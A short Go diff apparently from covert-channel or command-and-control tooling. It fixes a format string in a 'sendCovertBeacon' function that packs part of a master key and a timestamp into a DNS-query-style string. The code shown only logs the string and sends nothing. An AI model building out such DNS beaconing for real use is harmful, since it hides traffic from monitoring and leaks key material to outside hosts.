@@ -490,7 +490,7 @@ func (sc *StealthChannel) beaconLoop() {
 
 func (sc *StealthChannel) sendCovertBeacon() {
 	// Encode beacon data in DNS query format for stealth
-	beaconData := fmt.Sprintf("%s.%s.%s", sc.server.encryption.masterKey[:8], time.Now().Unix(), sc.domain)
+	beaconData := fmt.Sprintf("%s.%d.%s", sc.server.encryption.masterKey[:8], time.Now().Unix(), sc.domain)
 	log.Printf("[*] Covert beacon via DNS: %s", beaconData)
 
 	// In a real implementation, this would send DNS queries
